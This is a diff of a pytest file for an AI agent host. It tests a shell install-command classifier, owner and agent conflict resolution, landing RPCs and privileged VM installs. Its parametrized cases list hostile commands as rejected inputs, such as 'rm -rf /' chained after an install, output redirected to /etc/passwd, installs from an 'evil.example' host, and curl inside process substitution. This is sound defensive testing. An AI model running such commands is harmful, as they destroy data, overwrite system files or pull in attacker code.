@@ -264,11 +264,15 @@ def test_edit_program_set() -> None:
 
 
 @pytest.mark.parametrize("command,expected", [
-    ("apk add cowsay", True), ("pip install requests", True), ("pip3 install -q rich", True),
-    ("npm i -g left-pad", True), ("npm install --global typescript", True),
+    ("apk add cowsay", True), ("pip install requests", True), ("pip3 install -q rich==13.1", True),
+    ("npm i -g left-pad", True), ("npm install --global typescript@5.4", True),
     ("pip install --target vendor requests", False), ("pip install --user x", False),
     ("npm install left-pad", False), ("apk add x && rm -rf /", False), ("apk add x; curl y", False),
-    ("pip install $(cat reqs)", False), ("echo apk add x", False),
+    ("pip install $(cat reqs)", False), ("echo apk add x", False), ("apk add x &", False),
+    ("pip install x > /etc/passwd", False), ("pip install ${X}", False),
+    ("pip install git+https://evil.example/x", False), ("pip install ./local", False),
+    ("pip install -r requirements.txt", False), ("pip install --index-url https://x y", False),
+    ("pip install /tmp/x.whl", False), ("npx --yes cowsay", False), ("apk add <(curl x)", False),
 ])
 def test_install_commands(command, expected) -> None:
     from agent_host.adapters.tools.shell.plugin import is_install_command
@@ -282,3 +286,95 @@ async def test_an_install_runs_privileged_in_the_vm_without_a_workspace(ph) -> N
     run = ph["app"].runs[0]
     assert run["vm"] is True and run["vm_install"] is True and "vm_workspace" not in run
     assert run["vm_proxy"]["user"] == "shell"
+
+
+
+def test_owner_resolves_a_conflict_either_way(env) -> None:
+    root = str(env["real"])
+    env["registry"].prepare(TASK, [root])
+    clone = _clone(env)
+    (env["real"] / "a.txt").write_text("owner\n")
+    (clone / "a.txt").write_text("agent\n")
+    reports = env["registry"].land(TASK, [{"root": root, "clone": str(clone)}],
+                                   [{"root": root, "relative": "a.txt", "kind": "upsert"}], TASK)
+    assert reports[0][1].conflicts
+    landed = env["registry"].resolve_conflict(TASK, root, "a.txt", "agent", str(clone), TASK)
+    assert [i.action for i in landed.landed] == ["replaced"]
+    assert (env["real"] / "a.txt").read_text() == "agent\n"
+    with pytest.raises(ValueError):  # resolved: no longer a conflict
+        env["registry"].resolve_conflict(TASK, root, "a.txt", "agent", str(clone), TASK)
+    # Undo the owner's "take the agent's" from the landed token: their version is back.
+    env["registry"].lander.undo.reverse(landed.landed[0].undo_token)
+    assert (env["real"] / "a.txt").read_text() == "owner\n"
+
+
+def test_keeping_yours_refreshes_the_clone_next_run(env) -> None:
+    root = str(env["real"])
+    env["registry"].prepare(TASK, [root])
+    clone = _clone(env)
+    (env["real"] / "b.txt").write_text("owner b\n")
+    (clone / "b.txt").write_text("agent b\n")
+    env["registry"].land(TASK, [{"root": root, "clone": str(clone)}],
+                         [{"root": root, "relative": "b.txt", "kind": "upsert"}], TASK)
+    assert env["registry"].prepare(TASK, [root]) == []  # conflicted: never refreshed over
+    env["registry"].resolve_conflict(TASK, root, "b.txt", "yours", str(clone), TASK)
+    assert env["registry"].prepare(TASK, [root]) == [{"root": root, "paths": ["b.txt"]}]
+
+
+def test_landing_rpcs_validate_and_answer(env) -> None:
+    import json as _json
+
+    from agent_host.adapters.tools.shell.landing_ipc import LandingIPCHandlers
+
+    class Plugin:
+        def __init__(self, registry: Any) -> None:
+            self.registry = registry
+
+        def _registry(self) -> Any:
+            return self.registry
+
+    class Req:
+        def __init__(self, params: dict[str, Any]) -> None:
+            self.id, self.params = "r", params
+
+    class Client:
+        def __init__(self) -> None:
+            self.sent: list[dict[str, Any]] = []
+
+        async def send(self, data: bytes) -> None:
+            self.sent.append(_json.loads(data))
+
+    handlers = LandingIPCHandlers(Plugin(env["registry"]))
+    client = Client()
+    asyncio.run(handlers.handle_undo(Req({"token": "nope"}), client))
+    asyncio.run(handlers.handle_undo(Req({"token": "land-unknown"}), client))
+    asyncio.run(handlers.handle_resolve(Req({"keep": "agent"}), client))
+    assert [m["error"]["data"]["reason"] for m in client.sent] == ["invalid_params", "not_found",
+                                                                  "invalid_params"]
+
+
+
+@pytest.mark.asyncio
+async def test_an_install_is_carded_even_in_edit_and_runs_the_checked_argv(ph) -> None:
+    from agent_host.contracts.ports.access import bind_workspace, reset_workspace
+    from agent_host.contracts.types.agent_environment import AccessMode
+
+    class EditModes:
+        def mode_for(self, workspace_id: str) -> AccessMode:
+            return AccessMode.EDIT
+
+        def folder_for(self, workspace_id: str) -> None:
+            return None
+
+        def read_only_folders(self) -> list[str]:
+            return []
+
+    ph["plugin"].configure(access=EditModes())
+    token = bind_workspace("site")
+    try:
+        await _edit(ph, "pip   install  -q   requests")
+    finally:
+        reset_workspace(token)
+    run = ph["app"].runs[0]
+    assert run["command"] == "pip install -q requests"  # rebuilt from the checked words
+    assert run["vm_install"] is True
